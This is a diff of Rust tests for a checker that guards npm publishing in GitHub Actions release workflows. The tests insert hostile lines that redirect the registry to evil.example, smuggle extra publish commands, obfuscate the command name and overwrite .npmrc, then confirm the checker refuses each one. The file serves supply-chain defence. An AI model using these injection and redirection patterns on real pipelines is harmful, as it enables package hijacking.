@@ -764,18 +764,6 @@ fn rubygems_host_is_refused() {
 }
 
 #[test]
-fn npm_config_registry_in_any_case_is_refused() {
-    let out = check(&broken(
-        "      - name: Publish\n",
-        "      - name: Publish\n        env:\n          npm_config_registry: https://example.com\n",
-    ));
-    assert_refused(
-        &out,
-        "the workflow names NPM_CONFIG_REGISTRY, which redirects a registry",
-    );
-}
-
-#[test]
 fn a_cargo_registries_variable_is_refused() {
     let out = check(&broken(
         "\njobs:\n",
@@ -818,288 +806,210 @@ fn a_tracked_cargo_config_is_refused() {
     );
 }
 
-// 11. npm publish and gem push name their registry and run no scripts.
+// 11. npm publish runs only as release.yml's two exact lines; gem push names
+// its registry.
 
-#[test]
-fn npm_publish_running_scripts_is_refused() {
-    let out = check(&broken(
-        "npm publish ./dist/a.tgz --access public --ignore-scripts \\",
-        "npm publish ./dist/a.tgz --access public \\",
-    ));
-    assert_refused(&out, "publish-npm: npm publish without --ignore-scripts");
-}
+const DRY_RUN: &str = "npm publish \"./dist/$stem.tgz\" --dry-run --access public --ignore-scripts --registry https://registry.npmjs.org/";
+const PUBLISH: &str = "scripts/release/publish-if-missing npm \"$name\" \"$VERSION\" -- npm publish \"./dist/$stem.tgz\" --access public --ignore-scripts --registry https://registry.npmjs.org/";
+const NOT_ALLOWED: &str = "a line mentioning npm publish isn't one of the allowed lines: ";
 
-#[test]
-fn npm_publish_to_another_registry_is_refused() {
-    let out = check(&broken(
-        "--dry-run --ignore-scripts --registry https://registry.npmjs.org/",
-        "--dry-run --ignore-scripts --registry https://example.com/",
-    ));
-    assert_refused(
-        &out,
-        "build: npm publish without --registry https://registry.npmjs.org/",
-    );
-}
-
-// npm reads `dist/a.tgz` as the GitHub repo `dist/a.tgz` and fails to fetch
-// it; the tarball is always `./dist/<name>.tgz`, wherever it sits among the
-// flags.
-const PUBLISH: &str = "npm publish ./dist/a.tgz --access public --ignore-scripts \\";
-
+/// Refused for a line mentioning npm publish that isn't allowed: with the
+/// publish line gone, the workflow also publishes no npm package.
 #[track_caller]
-fn assert_tarball_refused(publish: &str, problem: &str) {
-    assert_refused(&check(&broken(PUBLISH, publish)), problem);
-}
-
-#[test]
-fn npm_publish_of_a_tarball_without_a_dot_slash_path_is_refused() {
-    assert_tarball_refused(
-        "npm publish \"dist/$file\" --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball \"dist/$file\" must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_of_the_current_directory_is_refused() {
-    assert_tarball_refused(
-        "npm publish ./ --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball ./ must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_of_a_package_directory_is_refused() {
-    assert_tarball_refused(
-        "npm publish ./bindings/node --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball ./bindings/node must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_of_an_absolute_path_outside_dist_is_refused() {
-    assert_tarball_refused(
-        "npm publish /tmp/a.tgz --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball /tmp/a.tgz must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_of_a_file_that_is_not_a_tgz_is_refused() {
-    assert_tarball_refused(
-        "npm publish ./dist/a.tar --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball ./dist/a.tar must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_reads_a_tarball_named_after_its_flags() {
-    assert_tarball_refused(
-        "npm publish --access public --ignore-scripts dist/a.tgz \\",
-        "publish-npm: npm publish's tarball dist/a.tgz must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_with_its_tarball_after_its_flags_passes() {
-    let out = check(&broken(
-        PUBLISH,
-        "npm publish --access public --ignore-scripts ./dist/a.tgz \\",
-    ));
-    assert!(out.status.success(), "{}", text(&out));
-}
-
-#[test]
-fn npm_publish_naming_no_tarball_says_so() {
-    assert_tarball_refused(
-        "npm publish --access public --ignore-scripts \\",
-        "publish-npm: npm publish names no tarball",
-    );
-}
-
-#[test]
-fn npm_publish_naming_two_tarballs_is_refused() {
-    assert_tarball_refused(
-        "npm publish ./dist/a.tgz ./dist/b.tgz --access public --ignore-scripts \\",
-        "publish-npm: npm publish names more than one tarball",
-    );
-}
-
-#[test]
-fn npm_publish_by_its_path_is_held_to_the_same_rule() {
-    let out = check(&broken(
-        "npm publish ./dist/a.tgz --access public --ignore-scripts \\",
-        "/usr/local/bin/npm publish ./dist/a.tgz --access public \\",
-    ));
-    assert_refused(&out, "publish-npm: npm publish without --ignore-scripts");
-}
-
-#[test]
-fn npm_publish_by_its_path_is_a_credential_step() {
-    let out = check(&broken(
-        "          npm publish ./dist/a.tgz --access public --ignore-scripts \\\n            --registry https://registry.npmjs.org/\n",
-        "          /usr/bin/npm publish ./dist/a.tgz --access public --ignore-scripts \\\n            --registry https://registry.npmjs.org/\n      - run: gem install rake\n",
-    ));
-    assert_refused(
-        &out,
-        "publish-npm installs after its credential step: gem install rake",
-    );
-}
-
-#[test]
-fn npm_publish_by_a_quoted_relative_path_is_held_to_the_same_rule() {
-    assert_tarball_refused(
-        "\"node_modules/.bin/npm\" publish ./ --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball ./ must be ./dist/<name>.tgz",
-    );
-}
-
-#[test]
-fn npm_publish_refuses_each_tarball_outside_dist_and_each_unknown_flag() {
-    let cases = [
-        (
-            "./dist/../x.tgz",
-            "npm publish's tarball ./dist/../x.tgz must be ./dist/<name>.tgz",
-        ),
-        (
-            "./dist/sub/x.tgz",
-            "npm publish's tarball ./dist/sub/x.tgz must be ./dist/<name>.tgz",
-        ),
-        (
-            "../x.tgz",
-            "npm publish's tarball ../x.tgz must be ./dist/<name>.tgz",
-        ),
-        (
-            "github:a/b",
-            "npm publish's tarball github:a/b must be ./dist/<name>.tgz",
-        ),
-        (
-            "'./dist/a.tgz\"",
-            "npm publish's tarball './dist/a.tgz\" must be ./dist/<name>.tgz",
-        ),
-        (
-            "./dist/*.tgz",
-            "npm publish's tarball ./dist/*.tgz must be ./dist/<name>.tgz",
-        ),
-        (
-            "./dist/a?.tgz",
-            "npm publish's tarball ./dist/a?.tgz must be ./dist/<name>.tgz",
-        ),
-        (
-            "./dist/{a,b}.tgz",
-            "npm publish's tarball ./dist/{a,b}.tgz must be ./dist/<name>.tgz",
-        ),
-        (
-            "./dist/a.tgz --workspace bindings/node",
-            "npm publish's flag --workspace isn't allowed",
-        ),
-        (
-            "./dist/a.tgz -w bindings/node",
-            "npm publish's flag -w isn't allowed",
-        ),
-        (
-            "./dist/a.tgz --workspaces",
-            "npm publish's flag --workspaces isn't allowed",
-        ),
-        ("./dist/a.tgz -ws", "npm publish's flag -ws isn't allowed"),
-        (
-            "./dist/a.tgz --userconfig ./u",
-            "npm publish's flag --userconfig isn't allowed",
-        ),
-        (
-            "--cache ./dist/a.tgz",
-            "npm publish's flag --cache isn't allowed",
-        ),
-        ("-C ./dist/a.tgz", "npm publish's flag -C isn't allowed"),
-    ];
-    for (args, problem) in cases {
-        let out = check(&broken(
-            PUBLISH,
-            &format!("npm publish {args} --access public --ignore-scripts \\"),
-        ));
-        let stderr = String::from_utf8_lossy(&out.stderr);
-        assert_eq!(
-            out.status.code(),
-            Some(1),
-            "{args:?} passed:\n{}",
-            text(&out)
-        );
-        assert!(
-            stderr.contains(&format!("publish-npm: {problem}")),
-            "{args:?}:\n{stderr}"
-        );
-        assert_eq!(stderr.lines().count(), 1, "{args:?}:\n{stderr}");
-    }
-}
-
-#[test]
-fn npm_publish_takes_its_known_flags_in_either_form_and_a_quoted_tarball() {
-    let cases = [
-        "npm publish './dist/a.tgz' --access public --ignore-scripts \\",
-        "npm publish \"./dist/$stem.tgz\" --access=public --tag=next --ignore-scripts \\",
-        "npm publish ./dist/a.tgz --tag next --otp 123456 --provenance --access public --ignore-scripts \\",
-        "npx npm@11.20.0 publish ./dist/a.tgz --access public --ignore-scripts \\",
-    ];
-    for publish in cases {
-        let out = check(&broken(PUBLISH, publish));
-        assert_eq!(
-            out.status.code(),
-            Some(0),
-            "{publish:?} refused:\n{}",
-            text(&out)
-        );
-        assert_passes(&out, 6);
-    }
-}
-
-// Detection fails toward refusing: a line that mentions npm and then
-// publish but isn't read as an npm publish is refused.
-#[test]
-fn npm_publish_in_a_form_workflow_check_cant_read_is_refused() {
-    let cases = [
-        "\\npm publish ./dist/a.tgz --access public --ignore-scripts \\",
-        "(npm publish ./dist/a.tgz --access public --ignore-scripts \\",
-        "echo $(npm publish ./dist/a.tgz --access public --ignore-scripts \\",
-        "echo `npm publish ./dist/a.tgz --access public --ignore-scripts \\",
-        "bash -c 'npm  publish ./dist/a.tgz --access public --ignore-scripts' \\",
-    ];
-    for publish in cases {
-        let out = check(&broken(PUBLISH, publish));
-        let stderr = String::from_utf8_lossy(&out.stderr);
-        assert_eq!(
-            out.status.code(),
-            Some(1),
-            "{publish:?} passed:\n{}",
-            text(&out)
-        );
-        assert!(
-            stderr.contains(
-                "publish-npm: a line mentions npm publish in a form workflow-check can't read"
-            ),
-            "{publish:?}:\n{stderr}"
-        );
-        assert_eq!(stderr.lines().count(), 1, "{publish:?}:\n{stderr}");
-    }
-}
-
-#[test]
-fn npm_publish_in_a_form_workflow_check_cant_read_is_a_credential_step() {
-    let out = check(&broken(
-        "          npm publish ./dist/a.tgz --access public --ignore-scripts \\\n            --registry https://registry.npmjs.org/\n",
-        "          (npm publish ./dist/a.tgz --access public --ignore-scripts \\\n            --registry https://registry.npmjs.org/)\n      - run: gem install rake\n",
-    ));
+fn assert_not_allowed(out: &Output, job: &str) {
+    assert_eq!(out.status.code(), Some(1), "{}", text(out));
     let stderr = String::from_utf8_lossy(&out.stderr);
+    let problem = format!("workflow-check: {job}: {NOT_ALLOWED}");
+    assert!(stderr.lines().any(|l| l.starts_with(&problem)), "{stderr}");
+    let other = "workflow-check: no npm publish: the workflow publishes no npm package";
     assert!(
-        stderr.contains("publish-npm installs after its credential step: gem install rake"),
+        stderr
+            .lines()
+            .all(|l| l.starts_with(&problem) || l == other),
         "{stderr}"
     );
 }
 
+/// good.yml with publish-npm's publish line replaced by `line`.
+fn publishing(line: &str) -> String {
+    broken(
+        &format!("          {PUBLISH}\n"),
+        &format!("          {line}\n"),
+    )
+}
+
 #[test]
-fn npm_publish_through_npx_is_held_to_the_same_rule() {
-    assert_tarball_refused(
-        "npx npm@11.20.0 publish dist/a.tgz --access public --ignore-scripts \\",
-        "publish-npm: npm publish's tarball dist/a.tgz must be ./dist/<name>.tgz",
+fn every_other_line_mentioning_npm_publish_is_refused() {
+    let evil = "https://evil.example/";
+    let cases = [
+        // npm reads words after a redirection, and a comment hides flags.
+        format!("{PUBLISH} 2>/dev/null --workspaces"),
+        format!("{PUBLISH} >log --registry {evil}"),
+        PUBLISH.replace(" --ignore-scripts --registry https://registry.npmjs.org/", " # --ignore-scripts --registry https://registry.npmjs.org/"),
+        // npm takes the last --registry; a value flag gives way to a flag.
+        format!("{PUBLISH} --registry {evil}"),
+        format!("{PUBLISH} --registry={evil}"),
+        PUBLISH.replace("--access public", &format!("--access --@techycorp:registry={evil}")),
+        PUBLISH.replace("--access public", "--access public --workspaces"),
+        // A second publish on the line, read or not.
+        format!("{PUBLISH}; (npm publish ./evil.tgz)"),
+        format!("{PUBLISH} && echo $(npm publish ./evil.tgz)"),
+        format!("{PUBLISH}; bash -c 'npm publish ./evil.tgz'"),
+        format!("{PUBLISH}; \\npm publish ./evil.tgz"),
+        format!("{DRY_RUN} && {PUBLISH}"),
+        format!("{PUBLISH}; echo --dry-run"),
+        // Spellings of npm and publish.
+        "n\\pm publish ./dist/a.tgz".to_owned(),
+        "np''m publish ./dist/a.tgz".to_owned(),
+        "\"np\"m publish ./dist/a.tgz".to_owned(),
+        "npm pub''lish ./dist/a.tgz".to_owned(),
+        "npm pub\\lish ./dist/a.tgz".to_owned(),
+        "NPM publish ./dist/a.tgz".to_owned(),
+        "/usr/bin/npm publish \"./dist/$stem.tgz\" --access public --ignore-scripts --registry https://registry.npmjs.org/".to_owned(),
+        "npx npm@11.20.0 publish \"./dist/$stem.tgz\" --access public --ignore-scripts --registry https://registry.npmjs.org/".to_owned(),
+        // Something before or after the allowed line.
+        format!("X=1 {PUBLISH}"),
+        format!("env X=1 {PUBLISH}"),
+        format!("{PUBLISH} --dry-run"),
+        format!("{PUBLISH} &"),
+    ];
+    for line in &cases {
+        let out = check(&publishing(line));
+        assert_not_allowed(&out, "publish-npm");
+    }
+}
+
+#[test]
+fn an_allowed_line_split_by_a_continuation_is_refused() {
+    let (head, tail) = PUBLISH.split_at(PUBLISH.find(" --registry").unwrap());
+    let out = check(&publishing(&format!(
+        "{head} \\\n          {}",
+        tail.trim_start()
+    )));
+    assert_not_allowed(&out, "publish-npm");
+}
+
+#[test]
+fn a_continuation_before_an_allowed_line_is_refused() {
+    let out = check(&publishing(&format!("X=1 \\\n          {PUBLISH}")));
+    assert_not_allowed(&out, "publish-npm");
+}
+
+#[test]
+fn a_line_mentioning_npm_publish_in_an_actions_input_is_refused() {
+    let out = check(&broken(
+        "        with:\n          package-manager-cache: false\n",
+        "        with:\n          package-manager-cache: false\n          script: npm publish ./evil.tgz\n",
+    ));
+    assert_refused(
+        &out,
+        &format!("publish-npm: {NOT_ALLOWED}npm publish ./evil.tgz"),
     );
+}
+
+#[test]
+fn the_publish_line_outside_publish_npm_is_refused() {
+    let out = check(&broken(
+        &format!("      - name: Build\n        run: {DRY_RUN}\n"),
+        &format!("      - name: Build\n        run: {PUBLISH}\n"),
+    ));
+    assert_not_allowed(&out, "build");
+}
+
+#[test]
+fn a_workflow_without_the_publish_line_is_refused() {
+    let out = check(&publishing("echo nothing"));
+    assert_refused(
+        &out,
+        "no npm publish: the workflow publishes no npm package",
+    );
+}
+
+#[test]
+fn the_publish_line_is_a_credential_step() {
+    let out = check(&publishing(&format!(
+        "{PUBLISH}\n      - run: npm install left-pad"
+    )));
+    assert_refused(
+        &out,
+        "publish-npm installs after its credential step: npm install left-pad",
+    );
+}
+
+#[test]
+fn the_dry_run_line_is_no_credential_step() {
+    let out = check(&publishing(&format!(
+        "{DRY_RUN}\n      - run: npm install --ignore-scripts left-pad\n      - run: |\n          {PUBLISH}"
+    )));
+    assert_passes(&out, 6);
+}
+
+#[test]
+fn npm_config_in_any_case_and_form_is_refused() {
+    for (from, to) in [
+        (
+            "      - name: Publish\n",
+            "      - name: Publish\n        env:\n          npm_config_userconfig: /tmp/x\n",
+        ),
+        (
+            "\njobs:\n",
+            "\nenv:\n  NPM_CONFIG_REGISTRY: https://example.com\n\njobs:\n",
+        ),
+        (
+            &format!("          {PUBLISH}\n"),
+            &format!(
+                "          echo 'npm_config_@techycorp:registry=https://evil.example/' >> \"$GITHUB_STEP_SUMMARY\"\n          {PUBLISH}\n"
+            ),
+        ),
+    ] {
+        assert_refused(
+            &check(&broken(from, to)),
+            "the workflow names NPM_CONFIG_, which redirects a registry",
+        );
+    }
+}
+
+#[test]
+fn an_npmrc_named_in_the_workflow_is_refused() {
+    let out = check(&publishing(&format!(
+        "echo registry=https://evil.example/ > ~/.npmrc\n          {PUBLISH}"
+    )));
+    assert_refused(
+        &out,
+        "the workflow names .NPMRC, which redirects a registry",
+    );
+}
+
+#[test]
+fn an_environment_write_in_a_job_that_publishes_to_npm_is_refused() {
+    for file in ["GITHUB_ENV", "GITHUB_PATH"] {
+        let out = check(&publishing(&format!(
+            "echo x >> \"${file}\"\n          {PUBLISH}"
+        )));
+        assert_refused(
+            &out,
+            &format!("publish-npm writes ${file} in a job that runs npm publish"),
+        );
+        let out = check(&broken(
+            &format!("      - name: Build\n        run: {DRY_RUN}\n"),
+            &format!(
+                "      - name: Build\n        run: |\n          echo x >> \"${file}\"\n          {DRY_RUN}\n"
+            ),
+        ));
+        assert_refused(
+            &out,
+            &format!("build writes ${file} in a job that runs npm publish"),
+        );
+    }
+}
+
+#[test]
+fn an_environment_write_in_a_job_without_npm_publish_passes() {
+    let out = check(&broken(
+        "      - run: echo checked\n",
+        "      - run: echo x >> \"$GITHUB_ENV\"\n",
+    ));
+    assert_passes(&out, 6);
 }
 
 #[test]
